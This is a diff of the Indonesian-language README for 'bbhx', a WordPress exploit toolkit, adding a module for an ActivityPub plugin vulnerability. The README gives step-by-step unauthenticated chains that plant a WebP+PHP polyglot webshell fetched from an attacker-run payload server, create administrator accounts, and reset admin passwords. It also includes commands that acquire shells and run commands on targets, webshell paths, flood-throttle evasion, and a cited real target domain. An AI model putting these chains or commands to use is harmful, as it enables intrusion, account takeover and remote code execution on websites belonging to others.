@@ -1,6 +1,6 @@
 # bbhx — WordPress Exploit Toolkit
 
-**Versi:** `2.5.0`
+**Versi:** `2.6.0`
 **Bahasa:** PHP 8.1+ (CLI, multi-file: `bbhx.php` + `lib/*.php`)
 **Dites di:** Windows + PHP 8.2.12, WordPress 7.2 (lab lokal)
 **Metode:** recon → cari vuln → unauth / brute / login → **dapetin webshell PHP** → eksekusi command
@@ -23,7 +23,21 @@ Yang diambil dari pendekatan `php2shell` cuma **metodenya** — pola umum recon 
 
 ## Versi
 
-### v2.5.0 (rilis terakhir) — split code ke `lib/` + modul The Events Calendar (CVE-2026-78006 / CVE-2026-78159)
+### v2.6.0 (rilis terakhir) — modul ActivityPub (CVE-2026-131965) + payload server built-in
+
+- **Modul unauth baru** buat `activitypub` ≤ 9.4.3 (patched di 9.4.4: cache cuma nyimpan jpg/png — `OUTPUT_FORMATS`):
+  - **Rantai**: komentar anonymous berisi block `wp:activitypub/emoji {"url":"<payload>"}` -> redirect moderation-preview -> komentar ke-render (`comment_text` -> `Comment::render_blocks()` priority 5 -> `render_emoji_block()`) -> URL payload lewat filter `activitypub_remote_media_url` (context `emoji`) -> `Emoji::import()` -> **remote media cache** nge-download payload dan nyimpan di `wp-content/uploads/activitypub/emoji/<host payload>/<md5(url path)>.<ext>`.
+  - **Kenapa `.php` bisa lolos**: core `download_url()` nge-rename temp file ngikut filename `Content-Disposition` -> temp jadi `<n a's>.php`. `validate_mime_type()` ActivityPub lolos semua (finfo `image/webp`, `getimagesize`, `file_is_displayable_image`, `wp_check_filetype_and_ext`) tapi Method 4 (rename ke ekstensi mime) **gagal**: `<n a's>.php` -> `<n a's>.webp` = n+5 karakter — n=251 -> 256 > limit komponen 255. `optimize_image()`: editor **bisa load** webp-nya tapi `save()` ke nama 256 char juga gagal (`WP_Error`) -> balikin file apa adanya -> `cache()` nyimpan sbg `<hash>.php` = **webshell polyglot** (byte WebP di depan + `<?php ... ?>` di ekor; handler `?bbhx=` + `ob_end_clean` buat buang prefix biner).
+  - **Payload server built-in** (baru di bbhx — modul lain murni request/response): `try_activitypub()` nyalain `php -S 0.0.0.0:<port>` + router generated yang serve `/p/<n>` = polyglot + header `Content-Type: image/webp` + `Content-Disposition: attachment; filename=<n a's>.php`. Port: **8080 atau 80** (`wp_http_validate_url`/`http_allowed_safe_ports` = 80/443/8080 + port site). Host payload = IP lokal yang bisa dijangkau target (localhost -> `127.0.0.1`; remote -> trik UDP socket `socket_getsockname`, fallback `gethostbyname(gethostname())`). Port yang udah serve payload (orphan run sebelumnya) **dipakai ulang**; port yang dijawab server lain (mis. WP di 8080) di-skip. Matinya: `proc_terminate` + `taskkill /F /T` (Windows).
+  - **Ladder n** = `[251, 222, 200, 150, 100, 50, 25, 10]`: n=251 pas limit komponen 255 (`.php` 255 lolos, `.webp` 256 gagal — Linux/macOS/Docker + Windows yang toleran long path); n=222 buat Windows MAX_PATH 260 + tempdir 33 karakter (`C:\Users\<u>\AppData\Local\Temp`); rung berikutnya buat tempdir panjang (n = 255 − len(tempdir)). Rung yang mendarat `.webp`/`.jpg` = rename gak gagal di FS target -> rung berikutnya. Comment flood WP = 15 detik (`wp_throttle_comment_flood`) -> sleep 16 detik antar rung + retry sekali kalau kena 429.
+  - **Opsi baru `--ap-url URL`**: payload server manual (kalau target gak bisa balik ke mesin bbhx — mis. remote di balik NAT). Server user harus serve `/p/<n>` dengan payload + header CD yang sama.
+  - Verifikasi: URL cache **deterministik** (`md5(path)` + direktori = host payload) — parse `<img class="emoji">` dari HTML preview cuma fallback (pending comment + anonim = walker kses nge-strip tag).
+- `vuln_db()` nambah `activitypub` max `9.4.3` (CVE-2026-131965, tipe `Comment -> Upload/RCE`); `probe_plugin_files()` nambah `activitypub.php`; versi dari `Stable tag` readme.txt.
+- `acquire_shell()`: activitypub masuk antrian `$unauth` (setelah ninja-forms-uploads) — shell langsung, bukan kredensial.
+- `selftest` nambah 2 cek: matching versi `activitypub` (9.4.3 kena; 9.4.4/9.5.0 aman) dan builder (`ap_polyglot` magic RIFF/WEBP + tail `<?php` bbhx, lint router generated, URL cache `md5(path)`, parser img emoji). Total jadi **22 cek**.
+- **Efek samping**: 1 komentar per rung (author `bbhx-ap<n>-<hex>`) nempel di post; file cache `<md5>.php` nyangkut di `uploads/activitypub/emoji/<host>`; proses payload server bisa jadi orphan setelah run (diserve ulang = dipakai lagi run berikutnya).
+
+### v2.5.0 — split code ke `lib/` + modul The Events Calendar (CVE-2026-78006 / CVE-2026-78159)
 
 - **Refactor: `bbhx.php` di-split** (monolith 2567 baris → entry 166 baris + 11 file di `lib/`). Perilaku **identik** (selftest 20 cek hijau sebelum/sesudah). Struktur baru:
 
@@ -237,6 +251,7 @@ php bbhx.php -u http://127.0.0.1:8080 cmd --cmd "whoami"
 | `--pe-conc N` | Koneksi paralel saat probe timing (default `40`). |
 | `--pe-time SEC` | Batas waktu total pencarian nama file via timing (default `180`). |
 | `--pe-alt` | Kalau versi > 4.2.1 (udah ditambal): coba upload biasa pakai ekstensi PHP alternatif (`php8`/`php9`/`php10`) yang mungkin diizinkan `file_types` admin. |
+| `--ap-url URL` | Payload server manual buat modul ActivityPub. Default: bbhx nyalain server sendiri (`php -S`, port 8080/80) — target harus bisa nge-reach mesin bbhx. URL = base; modul nge-append `/p/<n>`. Server user harus serve payload polyglot WebP+PHP + header `Content-Disposition` yg sama. |
 | `--json` | Output JSON murni di stdout (buat dipipe ke `jq` / tool lain). Log debug ke stderr. Gagal total tetap exit code 1. |
 | `--no-color` | Matiin warna ANSI. |
 | `--debug` | Log debug ke stderr (`[dbg] ...`). |
@@ -282,6 +297,11 @@ php bbhx.php -u http://target.local cmd --cmd "id; uname -a"
 # pakai shell yang udah ketemu manual
 php bbhx.php -u http://target.local cmd --shell-url "http://target.local/wp-content/uploads/simple-file-list/bbhxabc123.php" --cmd "ls -la"
 
+# ActivityPub (CVE-2026-131965): payload server otomatis (bbhx nyalain php -S di port 8080/80)
+php bbhx.php -u http://target.local shell
+# atau payload server manual (target gak bisa balik ke mesin bbhx, mis. NAT)
+php bbhx.php -u http://target.local shell --ap-url https://payload.example.com
+
 # output JSON murni
 php bbhx.php -u http://target.local enum --json > enum.json
 php bbhx.php -u http://target.local cmd --cmd "whoami" --json
@@ -306,7 +326,7 @@ php bbhx.php selftest
 4. **Acquire shell** (`acquire_shell()`), urutan strateginya:
    1. **Cache** — shell lama di state file masih hidup? pakai itu.
    2. **elFinder unauth (wp-file-manager ≤ 6.8, CVE-2020-25213)** — `cmd=open` ke `wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php` buat dapet `cwd.hash` + `cwd.url`, lalu `cmd=upload` ke root volume (`lib/files/`). Fallback bikin subfolder `bbhx` via `cmd=mkdir`.
-   3. **Plugin unauth lain** (semua tanpa kredensial, dicoba kalau plugin terdeteksi): `simple-file-list` ≤ 4.2.2, `revslider` ≤ 3.0.95, `wp-symposium` ≤ 14.11, `pro-elements` / `elementor-pro` ≤ 4.2.1, `forminator` ≤ 1.56.1, `ninja-forms-uploads` ≤ 3.3.26. Detail di [Modul unauth](#modul-unauth-tanpa-kredensial).
+   3. **Plugin unauth lain** (semua tanpa kredensial, dicoba kalau plugin terdeteksi): `simple-file-list` ≤ 4.2.2, `revslider` ≤ 3.0.95, `wp-symposium` ≤ 14.11, `pro-elements` / `elementor-pro` ≤ 4.2.1, `forminator` ≤ 1.56.1, `ninja-forms-uploads` ≤ 3.3.26, `activitypub` ≤ 9.4.3 (satu-satunya yang butuh **payload server** bbhx — lihat Catatan per modul). Detail di [Modul unauth](#modul-unauth-tanpa-kredensial).
    3b. **ACF Extended ≤ 0.9.1.1 (CVE-2025-13486)** — cari halaman yang bocorin nonce `acf.data` → `POST admin-ajax.php` `form[render]=wp_insert_user` → **bikin user administrator baru** tanpa login. Kredensialnya dipakai di tahap login berikutnya (jadi bukan shell langsung).
    3c. **The Events Calendar ≤ 6.17.3 (CVE-2026-78006/78159)** — komentar anonymous di halaman event isinya block `wp:legacy-widget` → moderation-preview → `do_blocks()` + forged `wp_hash` → gadget `Lazy_Post_Collection` (`array_map('wp_update_user', ...)`) / callable `classes` map → **reset password admin** tanpa login. Kredensialnya (admin + password hasil reset) dipakai di tahap login berikutnya.
    4. **Login** (kredensial `-U/-P` atau akun admin hasil ACF Extended / The Events Calendar), lalu coba berurutan:
@@ -335,6 +355,7 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
 | `ninja-forms-uploads` | ≤ 3.3.26 | CVE-2026-0740 | `wp-admin/admin-ajax.php` → `action=nf_fu_get_new_nonce` (field_id random) lalu `action=nf_fu_upload` multipart file `image.jpg` + parameter `image_jpg=<nama tujuan>` | ≤ 3.3.24: `wp-content/<shell>.php` (traversal `../../../`); 3.3.25/3.3.26: `wp-content/uploads/ninja-forms/tmp/<shell>.phtml` / `.pht` |
 | `acf-extended` | 0.9.0.5 – 0.9.1.1 | CVE-2025-13486 | halaman form ACF → nonce `acf.data` → `wp-admin/admin-ajax.php` `action=acfe/form/render_form_ajax`, `form[render]=wp_insert_user` + `form[user_login/user_email/user_pass/role]` | **bukan shell:** bikin user administrator `bbhx_<hex>`; login → plugin zip upload → `wp-content/plugins/bbhxshell/bbhxshell.php` |
 | `the-events-calendar` | ≤ 6.17.3 | CVE-2026-78006 / 78159 | komentar di halaman event → block `wp:legacy-widget` (`idBase: tribe-widget-events-list`) → `wp-comments-post.php` → moderation-preview → gadget `Lazy_Post_Collection::__unserialize` (`array_map(callback, ids)`) / callable `classes` map → `wp_update_user` | **bukan shell:** reset password admin (ID 1–3) → login → plugin zip upload → `wp-content/plugins/bbhxshell/bbhxshell.php` |
+| `activitypub` | ≤ 9.4.3 | CVE-2026-131965 | komentar block `wp:activitypub/emoji` → `wp-comments-post.php` → moderation-preview → remote media cache; payload server bbhx (php -S) serve polyglot WebP+PHP dgn `Content-Disposition` nama `<n a's>.php` — rename `.webp` (n+5 char) gagal → ekstensi `.php` nyangkut | `wp-content/uploads/activitypub/emoji/<host payload>/<md5(path)>.php` (shell langsung, tanpa login; butuh post komentar open + payload server ke-reach target / `--ap-url`) |
 
 ### Catatan per modul
 
@@ -390,7 +411,22 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
   - **Rantai B (callable, CVE-2026-78159)**: payload plain-array `a:1:{s:7:"classes";a:3:{s:2:"ID";b:1;s:9:"user_pass";b:1;s:2:"zz";s:14:"wp_update_user";}}` lolos guard jujur (memang gak ada objek). Widget ke-render → `setup_arguments()` merge instance → template engine `extract()` → variable `$classes` → sub-template `messages.php` ngambil `$classes` (digabung default) → `tec_classes()` → `Element_Classes::parse_array()` → value string yang `is_callable()` **dipanggil** dengan `$this->results` → `wp_update_user(['ID'=>true,'user_pass'=>true])` → password admin jadi **"1"**. Butuh `messages.php` ke-load = widget query harus kosong → makanya `&tribe_paged=99` (page 99 → "no upcoming events"). (≤ 6.17.3 string callable dipanggil; 6.17.3.1+ cuma `Closure`.)
   - **Verifikasi & efek samping**: bukti sukses = `wp_login()` pakai password hasil reset (rantai A: pass random `Bbhx!<8hex>aA1`; rantai B: `1`) terhadap kandidat user dari recon + `admin`. Rantai A dicoba dulu, kalau gagal baru rantai B. Setelah login, shell lewat plugin zip upload (`wp-content/plugins/bbhxshell/bbhxshell.php`); tipe shell dilabel `[admin di-reset via the-events-calendar]`. Efek samping: **password user ID 1–3 di-reset** (rantai A) — catet kalau ada admin lain di situ. Komentar bbhx(n) nempel di post event (hapus manual kalau mau bersih).
   - **Versi ≥ 6.17.3.1**: `knownPatched` (versi > 6.17.3) → warning "udah ditambal" + skip, gak ada komentar diposting. (6.17.3.1–6.17.4: guard-bypass 78006 masih ada tapi gadget/callback dibatasi; 6.17.4.1+: `get_safe_widget_instance()` re-serialize → beneran ditambal.)
-- **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro`, `forminator` (khusus Forminator: changelog pertama di `readme.txt`), `ninja-forms-uploads`, `acf-extended`, `the-events-calendar` dari `readme.txt`; `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive).
+- **activitypub (CVE-2026-131965)** — modul unauth buat ActivityPub ≤ 9.4.3:
+  - **Syarat target**: plugin `activitypub` **aktif** ≤ 9.4.3 (9.4.4 nambal: `OUTPUT_FORMATS` cuma jpg/png + `get_cached_file()` cuma ngecek nama format output), ada **post yang komentarnya open**, dan **target bisa nge-reach payload server bbhx** (localhost/lab/LAN; target remote di balik NAT → `--ap-url`). Deteksi plugin lewat readme.txt = *installed*, belum tentu *active* — kalau nonaktif, block gak ke-render dan rung gagal jujur (kecuali file cache hasil run sebelumnya masih ada → `get()` hit → tetep sukses).
+  - **Delivery**: `POST /wp-comments-post.php` (tanpa login) berisi block `<!-- wp:activitypub/emoji {"url":"http://<payload-host>/p/<n>"} -->:x:<!-- /wp:activitypub/emoji -->` → redirect ke moderation-preview → `comment_text` filter → `Comment::render_blocks()` (**priority 5**, sebelum kses walker priority 40) → `render_emoji_block()` → filter `activitypub_remote_media_url` (context `emoji`) → `Emoji::import()`. Direktori cache = `wp_parse_url(payload, PHP_URL_HOST)`; nama file = `md5(URL path)` (`Emoji::generate_hash()` override) — **deterministik**, gak perlu brute-force nama.
+  - **Kses walker**: komentar pending + visitor anonim → `Walker_Comment::filter_comment_text()` nge-`wp_kses($text, array())` → SEMUA tag ke-strip dari HTML preview (img emoji ilang). Tapi download **tetep ke-trigger** (render_blocks priority 5 < kses priority 40) — makanya tool gak ngandelin img di HTML: URL cache dihitung deterministik; parsing `<img class="emoji">` cuma fallback (uploads di-alias).
+  - **Payload** (di-serve router generated via `php -S`): WebP 1×1 **valid** (VP8 lossy, 68 byte, base64 — sisi bbhx gak butuh GD) + `\n<?php ... ?>` shell di ekor (handler `?bbhx=` + `ob_end_clean` buat buang prefix biner). Header: `Content-Type: image/webp` + `Content-Disposition: attachment; filename=<n a's>.php`.
+    - Kenapa WebP valid, bukan broken VP8X kayak PoC wpscan? Di lab (PHP 8.2.12 + GD) broken VP8X **fatal** (`gd-webp cannot get webp info`), dan GIF palette juga fatal (`Palette image not supported by webp`) — dua-duanya ketemu pas reconstruct PoC. WebP valid: editor **bisa load**, tapi `save()` ke nama `<n a's>.webp` (n=251 → 256 char) gagal → `WP_Error` → `optimize_image()` balikin file apa adanya → ekstensi `.php` nyangkut. Mekanisme rename-fail sama persis kayak PoC; payload-nya lebih portabel.
+    - `download_url()` core: temp file `<basename-url>-<rand>.tmp` di-`rename()` ke filename Content-Disposition (`sanitize_file_name` + `validate_file`) → `<n a's>.php`.
+    - `validate_mime_type()`: finfo `image/webp` ∈ `DEFAULT_ALLOWED_MIME_TYPES` ✓, `getimagesize` ✓ (1×1), `file_is_displayable_image` ✓, `wp_check_filetype_and_ext` ✓; Method 4 rename `.php` → `.webp` = n+5 char → **gagal** (limit komponen 255; `WP_Filesystem_Direct::move` rename+copy dua-duanya false) → path tetap `.php`.
+    - `cache()`: `$ext = pathinfo($tmp_file)` = `php` → simpan sbg `<uploads>/activitypub/emoji/<host>/<md5(path)>.php`.
+  - **Payload server**: `proc_open(PHP_BINARY -S 0.0.0.0:<port> <router>)`; port **8080 terus 80** (`wp_http_validate_url` / `http_allowed_safe_ports` = 80/443/8080 + port site; URL port 80 ditulis tanpa `:80`). Host payload: target localhost → `127.0.0.1`; selain itu → IP lokal via trik UDP socket (`socket_connect` ke target:80 → `socket_getsockname`), fallback `gethostbyname(gethostname())`. Port yang udah serve payload (orphan run sebelumnya) **dipakai ulang** tanpa spawn; port yang dijawab server lain (mis. WP di 8080 → 301/404) di-skip. Cleanup: `proc_terminate` + `taskkill /F /T` (proc_terminate doang suka ninggalin orphan di Windows) + unlink router/log.
+  - **Ladder n** `[251, 222, 200, 150, 100, 50, 25, 10]`: n+4 ≤ limit & n+5 > limit → cuma SATU n yang bikin `.php` nyangkut per filesystem. 251 = limit komponen 255 (Linux/macOS/Docker + Windows long-path tolerant); 222 = Windows MAX_PATH 260 + tempdir 33 karakter; rung berikutnya = tempdir panjang (n = 255 − len(tempdir)). Rung mendarat `.webp`/`.jpg` → info + rung berikutnya; gak ada file → diagnostic.
+  - **Comment flood**: WP nge-throttle komentar < 15 detik (`wp_throttle_comment_flood`, balasan 429) → sleep 16 detik antar rung + retry sekali kalau 429. Author komentar di-random (`bbhx-ap<n>-<hex>`) biar gak kena duplicate.
+  - **Verifikasi**: `verify_shell` ke `<uploads>/activitypub/emoji/<host>/md5(path).php` (`?bbhx=echo BBHX_OK`). **Quirk**: file-nya polyglot — kalau output buffering target mati, output `cmd` ke-prefix byte WebP (handler ngobatin via `ob_end_clean`, best effort).
+  - **Efek samping**: komentar `bbhx-ap*` per rung nempel di post; file cache nyangkut di uploads; proses `php -S` bisa jadi orphan (dipakai ulang run berikutnya — aman, serve payload sama).
+  - **`--ap-url`**: base payload server manual; modul nge-append `/p/<n>`. Server user harus serve polyglot + header CD yg sama (router generated bisa dicontek). Kalau `/p/251` gak serve webp → warning jujur, tetap dicoba.
+- **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro`, `forminator` (khusus Forminator: changelog pertama di `readme.txt`), `ninja-forms-uploads`, `acf-extended`, `the-events-calendar`, `activitypub` dari `readme.txt`; `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive).
 
 ### Hasil tes lab lokal
 
@@ -415,6 +451,8 @@ Lab: WordPress 7.2 + SQLite, PHP 8.2.12, `php -S 127.0.0.1:8080`. Semua tes **ta
 | `the-events-calendar` | 6.17.3 (aktif) | zip wp.org `the-events-calendar.6.17.3` + theme **Twenty Twenty-One (classic)** + post event `?tribe_events=bbhx-lab-event` (komentar open, `showComments=yes`, row `wp_tec_occurrences` disuntik via lab) | `vuln` hit CVE-2026-78006; `shell` **tanpa `-U/-P`** → **rantai A**: gadget `Lazy_Post_Collection` → `array_map('wp_update_user', ...)` reset password admin → login OK → `plugin zip upload` → `wp-content/plugins/bbhxshell/bbhxshell.php` (tipe `[admin di-reset via the-events-calendar]`), `cmd` → `BBHX_CMD_OK` |
 | `the-events-calendar` | 6.17.3 (gadget diblok) | plugin sama + `custom_unserialize()` dipaksa `return null` di lab (mimik pembatasan 6.17.3.1+) | `shell` → rantai A gagal (gadget diblok, login pass random gagal) → **rantai B**: callable `classes` map → `Element_Classes::parse_array()` → `wp_update_user` → password admin jadi `1` → login OK → shell; `cmd` jalan |
 | `the-events-calendar` | 6.17.4.1 (dipalsuin patched) | plugin 6.17.3 + `Stable tag` readme diganti `6.17.4.1` | enum baca 6.17.4.1 → warning "udah ditambal" + skip, gak ada komentar diposting, `shell belum dapat` (jujur, gak ngaku) |
+| `activitypub` | 9.4.3 (aktif) | plugin asli zip wp.org `activitypub.9.4.3` | `vuln` hit CVE-2026-131965; `shell` **tanpa `-U/-P`** → payload server bbhx nyala di port 80 (8080 di-skip: dijawab WP) → komentar emoji → preview render → `.php` cache (`md5(path)`) → `cmd` OK; `--ap-url` OK; shell cache hidup |
+| `activitypub` | 9.4.4 (aktif) | plugin asli zip wp.org `activitypub.9.4.4` | enum baca 9.4.4 → warning "udah ditambal" + skip; `vuln` clean; jalur lain (acfe/tec/login) tetap jalan |
 
 Catatan jujur soal tes:
 
@@ -430,6 +468,14 @@ Catatan jujur soal tes:
   - **Rantai A vs B**: di 6.17.3 gadget callback bebas → rantai A selalu menang (dicoba dulu). Rantai B baru keliatan kalau rantai A digagalkan — lab **memblok gadget** (`custom_unserialize()` → `return null`, mimik pembatasan 6.17.3.1+) buat maksa rantai B nembak. Keduanya terbukti masing-masing ngirim `wp_update_user`.
   - **Bug fragment**: preview URL dari redirect mengandung `#comment-N`; `&tribe_paged=99` yang di-append mentah-mentah nyangkut di fragment (diabaikan WP) → rantai B gagal di run pertama. Fixed di `tec_render_preview()` (strip fragment dulu). Ini ketemu gara-gara tes lab, bukan dari dokumen.
   - **Belum dites**: plugin 6.17.4/6.17.4.1 asli (cuma readme dipalsuin 6.17.4.1 buat jalur skip), event URL dengan pretty permalink (`/event/<slug>/`), situs multi-admin (rantai A reset ID 1–3), & komentar yang langsung di-approve (lab pakai held + moderation preview).
+- `activitypub` di lab = **plugin asli 9.4.3 & 9.4.4 dari downloads.wordpress.org** (gak dipatch). Catatan:
+  - **Payload = WebP valid, bukan broken VP8X** kayak PoC wpscan: di lab PHP 8.2.12 + GD, broken VP8X fatal (`gd-webp cannot get webp info`) dan GIF palette juga fatal (`Palette image not supported by webp`) — dua-duanya ketemu pas reconstruct PoC. WebP 1×1 valid (VP8) lolos semua validasi, editor bisa load, dan yang bikin ekstensi `.php` nyangkut = rename/save ke nama 256 char gagal. Mekanisme rename-fail sama; payload lebih portabel.
+  - **Comment flood 15 detik** (`wp_throttle_comment_flood`) → POST komentar kedua < 15 detik balasan **429** (ketemu di lab) → tool sleep 16 detik antar rung + retry sekali.
+  - **Walker kses**: komentar pending + anonim → `wp_kses($text, array())` nge-strip semua tag dari HTML preview (img emoji ilang) — tapi download tetep ke-trigger (render_blocks priority 5 < kses 40). Makanya URL cache dihitung deterministik (`md5(path)`), bukan di-parse dari HTML.
+  - **Windows**: PHP di lab toleran path > 260 karakter (rename CD 289 char berhasil) tapi limit komponen 255 tetap ngefek → n=251 jalan. n=222 = fallback buat host Windows strict-MAX_PATH (tempdir 33 karakter) — belum keteso langsung di lab (lab long-path tolerant), ikut teori limit.
+  - **Orphan server**: `proc_terminate` doang suka gak matiin `php -S` di Windows → ditambahin `taskkill /F /T`; probe-first bikin orphan yang masih serve payload dipake ulang (gak spawn ganda).
+  - **Server lab lambat** (cron `action_scheduler_run_queue` + `rocket_preload_process_pending` tiap menit + `php -S` single-thread; 4–13 detik per render) → full chain pakai `--timeout 60`; wp-login 20 detik (default) bisa kena timeout di lab (brute xmlrpc multicall aman).
+  - **Belum dites**: rung ladder selain 251 (butuh host strict-MAX_PATH), `--ap-url` ke server beneran dari mesin lain, situs multi-post komentar closed semua, & uploads yang di-alias (baseurl ≠ `/wp-content/uploads`).
 
 ### Hasil tes target asli (usbypkp.ac.id)
 
@@ -456,7 +502,7 @@ Bukan lab — target beneran yang lo punya (nggak diubah apa-apa, cuma baca + su
 ## Output JSON (`--json`)
 
 - Stdout cuma JSON valid; pesan debug (`--debug`) ke stderr.
-- Key tergantung action, mis. `scan` → `tool`, `target`, `wp`, `plugins`, `themes`, `users`, `uploads`, `checks`, `vulns`, `wp_file_manager`; `shell` → `target`, `shell`, `pe_upload`; `cmd` → `cmd`.
+- Key tergantung action, mis. `scan` → `tool`, `target`, `wp`, `plugins`, `themes`, `users`, `uploads`, `checks`, `vulns`, `wp_file_manager`; `shell` → `target`, `shell`, `pe_upload`, `activitypub` (kalau jalur ActivityPub kepakai: `payload`, `port`, `rung`, `shell`, `comments`, `cached`); `cmd` → `cmd`.
 - `pe_upload` cuma muncul kalau jalur Elementor Forms kepakai: `{ "ext": "php", "status": "shell" | "found-noexec", "url": "...", "probes": 8790, "secs": 7.9 }`.
 - Contoh:
 
@@ -492,6 +538,8 @@ Disimpan di temp dir sistem (`sys_get_temp_dir()`, di Windows biasanya `%TEMP%`)
 | `bbhx_shell.php` | Payload webshell lokal yang diupload. |
 | `bbhx_plugin.zip` | Zip plugin `bbhxshell` (buat plugin zip upload). |
 | `bbhx_revslider.zip` | Zip `revslider/<shell>` (buat modul revslider). |
+| `bbhx_ap_router.php` | Router payload server ActivityPub (di-serve `php -S` port 8080/80; di-rewrite tiap run). |
+| `bbhx_ap_server.log` | Log stdout/stderr payload server ActivityPub. |
 
 Mau ngulang dari nol (biar gak pakai cache shell / cookie lama):
 
@@ -529,6 +577,13 @@ rm -f /tmp/bbhx_*
   - Butuh **halaman event** (`tribe_events` single) yang **komentarnya aktif & ke-render** + option TEC `showComments` nyala + **theme classic** (V2 template yang `do_blocks()` atas HTML komentar). Block theme yang ngambil alih template event → rantai mati.
   - **Efek samping rantai A**: password **user ID 1–3 di-reset** ke password random (biar bisa login). Kalau situs punya beberapa admin di ID itu, password mereka ikut ganti — catet/balikin kalau perlu.
   - Delivery lewat **komentar** (bukan upload file) → komentar `bbhx-<token>` nempel di post event; hapus manual kalau mau bersih.
+- **activitypub (CVE-2026-131965)**:
+  - Butuh **payload server ke-reach target**: bbhx nyalain `php -S` di port 8080/80 di mesin bbhx — kalau target remote dan gak bisa balik ke mesin bbhx (NAT), pakai `--ap-url` ke server yang serve payload sama (atau jalanin bbhx di VPS yang satu jangkauan sama target).
+  - Butuh **post yang komentarnya open** + plugin **aktif** (deteksi via readme = installed; nonaktif → block gak ke-render → rung gagal, kecuali cache lama masih ada).
+  - **Ladder n** bisa makan waktu: worst case 8 rung × (komentar + 16 detik flood sleep). Target Linux/normal → rung 1 (n=251) langsung kena.
+  - **Comment flood 15 detik** antar komentar (WP core) → rung ke-2+ butuh sleep.
+  - File shell = **polyglot WebP+PHP**: output `cmd` bisa ke-prefix byte biner kalau output buffering target mati.
+  - Versi < 8.0.0 di luar rentang CVE (cache udah ada sejak 5.6.0) — tool tetep nyoba + catatan jujur.
 - **Shell bisa ketinggalan di server** kalau verifikasi gagal (mis. zip revslider udah ekstrak tapi koneksi putus) — selalu bersih-bersih manual setelah tes.
 - **`brute` tanpa `-P`** pakai daftar password umum bawaan; tanpa `-U` pakai user `admin`.
 - **JSON mode**: kalau `shell` / `exploit` gagal total, tool langsung exit 1 tanpa output JSON (record `shell: null` gak sempat dicetak). Kalau sukses, stdout cuma JSON valid.
@@ -550,6 +605,7 @@ rm -f /tmp/bbhx_*
   - `wp-content/<shell>.php` (hasil traversal Ninja Forms File Uploads ≤ 3.3.24) atau `wp-content/uploads/ninja-forms/tmp/<shell>.pht` / `.phtml` / `.php` + folder `wp-content/uploads/ninja-forms/` (hasil NFU ≤ 3.3.26; kalau folder tmp gak dipakai form lain, hapus aja sekalian, tapi `.htaccess`-nya dibikin ulang plugin kalo upload lagi)
 - Akun admin yang dibikin modul ACF Extended (`bbhx_<6hex>`, role administrator): hapus lewat `php wp-cli.phar user delete <login>` atau wp-admin → Users (plus konten yang sempat dibuat akun itu kalau ada).
 - Modul The Events Calendar: (a) **password admin ID 1–3 ke-reset** (rantai A) — balikin kalau perlu; (b) **komentar `bbhx-<token>`** nempel di post event yang dipake delivery — hapus lewat `wp comment delete <id> --force` / Comments di wp-admin kalau mau bersih.
+- Modul ActivityPub: (a) **komentar `bbhx-ap*`** nempel di post yang dipake delivery — hapus lewat `wp comment delete <id> --force`; (b) **file cache** `wp-content/uploads/activitypub/emoji/<host>/*.php` (+ foldernya kalau kosong); (c) **proses payload server** (`php -S` port 80/8080) — kadang nyangkut sebagai orphan setelah run (serve payload sama; `taskkill` kalau ganggu); (d) temp `bbhx_ap_router.php` / `bbhx_ap_server.log` (dihapus pas stop; orphan bisa ninggalin).
 - Hapus state/cookie lokal: `Remove-Item "$env:TEMP\bbhx_*" -Force`.
 
 ---
@@ -584,6 +640,7 @@ Isi bawaan **v2.5.0**:
 | `ninja-forms-uploads` | ≤ 3.3.26 | CVE-2026-0740 | Ninja Forms File Uploads: POST temp-name (`image_jpg`) dipakai mentah → traversal `.php` (≤ 3.3.24) / `.pht` di tmp (≤ 3.3.26) unauth |
 | `acf-extended` | 0.9.0.5 – 0.9.1.1 | CVE-2025-13486 | `form[render]` callable di `prepare_form()` → `call_user_func_array(wp_insert_user)` = bikin admin unauth (butuh halaman form ACF buat nonce) |
 | `the-events-calendar` | ≤ 6.17.3 | CVE-2026-78006 / 78159 | komentar event → block `wp:legacy-widget` → gadget `Lazy_Post_Collection` (`array_map(callback,ids)`) / callable `classes` map → `wp_update_user` reset admin unauth (butuh halaman event + komentar aktif + V2 template) |
+| `activitypub` | ≤ 9.4.3 | CVE-2026-131965 | komentar block `wp:activitypub/emoji` → remote media cache nyimpan file `.php` (Content-Disposition + rename `.webp` 256 char gagal) — butuh payload server ke-reach target |
 
 ---
 
@@ -603,6 +660,7 @@ bbhx/
 │  ├─ mod-pe.php       # modul unauth: PRO Elements / Elementor Pro (CVE-2026-32475)
 │  ├─ mod-forms.php    # modul unauth: Forminator, Ninja Forms File Uploads, ACF Extended
 │  ├─ mod-tec.php      # modul unauth: The Events Calendar (CVE-2026-78006/78159)
+│  ├─ mod-activitypub.php # modul unauth: ActivityPub (CVE-2026-131965) emoji cache upload + payload server
 │  ├─ login.php        # strategi pasca-login: REST media, plugin zip, theme/plugin editor
 │  ├─ acquire.php      # orchestrator acquire_shell()
 │  └─ commands.php     # action CLI: scan/vuln/enum/brute/shell/cmd/exploit/selftest
@@ -626,3 +684,4 @@ Semua function tetap **global** (gak ada namespace/class baru kecuali `Http`); `
